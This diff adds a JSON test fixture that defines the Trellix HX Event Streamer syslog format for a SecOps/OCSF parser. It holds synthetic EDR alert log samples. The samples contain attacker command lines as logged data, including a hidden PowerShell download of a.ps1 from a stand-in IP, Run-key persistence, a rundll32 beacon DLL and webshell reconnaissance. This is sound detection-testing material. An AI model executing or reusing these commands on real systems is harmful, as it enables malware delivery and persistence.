@@ -1,0 +1,25 @@
+{
+  "id": "trellix_hx_es",
+  "category": "gsec_w8_edr_xdr_av",
+  "vendor": "Trellix HX Event Streamer",
+  "description": "Google SecOps [TRELLIX_HX_ES] (SYSLOG + KV, KV+JSON) — Trellix HX Event Streamer syslog key-value real-time endpoint process and alert stream",
+  "expected_format": "syslog",
+  "expected_class_uids": [
+    1007,
+    2004
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "device.hostname",
+    "process.name"
+  ],
+  "samples": [
+    "<134>Nov 14 23:05:10 trellix-hx01.corp.internal hx_event_streamer: event_type=\"processEvent\" timestamp=\"2026-11-14T23:05:10Z\" agent_id=\"hx-ag-3310\" hostname=\"SRV-WEB-04.corp.internal\" host_ip=\"10.30.4.14\" username=\"CORP\\svc_iis\" process_name=\"cmd.exe\" process_path=\"C:\\Windows\\System32\\cmd.exe\" cmd_line=\"cmd.exe /c whoami /all\" parent_process=\"w3wp.exe\" pid=\"4800\" parent_pid=\"2200\" sha256=\"42575a5e589a64876f3af12b6c31298400d672e3d89c4bd5b384b3a0c3219069\" alert_severity=\"High\" rule_name=\"Webshell Command Execution\"",
+    "<134>Nov 14 23:11:24 trellix-hx01.corp.internal hx_event_streamer: event_type=\"processEvent\" timestamp=\"2026-11-14T23:11:24Z\" agent_id=\"hx-ag-3311\" hostname=\"WKS-FIN-017.corp.internal\" host_ip=\"10.24.1.17\" username=\"CORP\\j.miller\" process_name=\"powershell.exe\" process_path=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" cmd_line=\"powershell.exe -NoP -W Hidden -c IWR http://198.51.100.51/a.ps1\" parent_process=\"winword.exe\" pid=\"4819\" parent_pid=\"2213\" sha256=\"81089fcad5a86696df1cbd206cc0e0edb71458fb866a660f6f776cffcbc15f1d\" alert_severity=\"High\" rule_name=\"Office Macro PowerShell\"",
+    "<134>Nov 14 23:18:42 trellix-hx01.corp.internal hx_event_streamer: event_type=\"fileWriteEvent\" timestamp=\"2026-11-14T23:18:42Z\" agent_id=\"hx-ag-3312\" hostname=\"SRV-APP-06.corp.internal\" host_ip=\"10.30.6.16\" username=\"CORP\\svc_app\" process_name=\"java.exe\" process_path=\"C:\\Program Files\\Java\\jdk-21\\bin\\java.exe\" cmd_line=\"java.exe -jar app.jar\" parent_process=\"services.exe\" pid=\"4838\" parent_pid=\"2226\" sha256=\"873d349187206bc91de7fdfc6658cc87e0f1879d029f1337e728dd73fc3e207e\" alert_severity=\"Critical\" rule_name=\"Java Process Dropped Executable\"",
+    "<134>Nov 14 23:25:19 trellix-hx01.corp.internal hx_event_streamer: event_type=\"regKeyEvent\" timestamp=\"2026-11-14T23:25:19Z\" agent_id=\"hx-ag-3313\" hostname=\"WKS-HR-008.corp.internal\" host_ip=\"10.22.0.8\" username=\"CORP\\s.patel\" process_name=\"reg.exe\" process_path=\"C:\\Windows\\System32\\reg.exe\" cmd_line=\"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Upd\" parent_process=\"cmd.exe\" pid=\"4857\" parent_pid=\"2239\" sha256=\"f0536d6de32942b0058b42f80cea3bc2f85e3627c16d0035ab6ce7c60c1e9bf7\" alert_severity=\"Medium\" rule_name=\"Registry Run Persistence\"",
+    "<134>Nov 14 23:32:03 trellix-hx01.corp.internal hx_event_streamer: event_type=\"ipv4NetworkEvent\" timestamp=\"2026-11-14T23:32:03Z\" agent_id=\"hx-ag-3314\" hostname=\"WKS-ENG-049.corp.internal\" host_ip=\"10.20.4.49\" username=\"CORP\\m.chen\" process_name=\"rundll32.exe\" process_path=\"C:\\Windows\\System32\\rundll32.exe\" cmd_line=\"rundll32.exe C:\\Temp\\beacon.dll,Start\" parent_process=\"explorer.exe\" pid=\"4876\" parent_pid=\"2252\" sha256=\"2bef069304306fe4271e0fa6a1edb450ebb1cf8745e7baeee6a02ad76dbada28\" alert_severity=\"High\" rule_name=\"Suspicious Outbound C2 Beacon\"",
+    "<134>Nov 14 23:39:41 trellix-hx01.corp.internal hx_event_streamer: event_type=\"processEvent\" timestamp=\"2026-11-14T23:39:41Z\" agent_id=\"hx-ag-3315\" hostname=\"DC01.corp.internal\" host_ip=\"10.10.1.10\" username=\"CORP\\adm_ops\" process_name=\"vssadmin.exe\" process_path=\"C:\\Windows\\System32\\vssadmin.exe\" cmd_line=\"vssadmin list shadows\" parent_process=\"cmd.exe\" pid=\"4895\" parent_pid=\"2265\" sha256=\"801b7a7b0c15b8045301dfac5dd5be0e4c756f86d1dee69bdaaff47315adcea5\" alert_severity=\"High\" rule_name=\"Shadow Copy Discovery\"",
+    "<134>Nov 14 23:46:55 trellix-hx01.corp.internal hx_event_streamer: event_type=\"dnsLookupEvent\" timestamp=\"2026-11-14T23:46:55Z\" agent_id=\"hx-ag-3316\" hostname=\"WKS-SALES-019.corp.internal\" host_ip=\"10.26.1.19\" username=\"CORP\\k.brooks\" process_name=\"wscript.exe\" process_path=\"C:\\Windows\\System32\\wscript.exe\" cmd_line=\"wscript.exe C:\\Users\\k.brooks\\Downloads\\inv.js\" parent_process=\"outlook.exe\" pid=\"4914\" parent_pid=\"2278\" sha256=\"2fc4285a4cffc2f65a0d45abcdf00719320bb0decc9093d7a25d4daa9060ce5a\" alert_severity=\"High\" rule_name=\"Script Malicious Domain Lookup\""
+  ]
+}
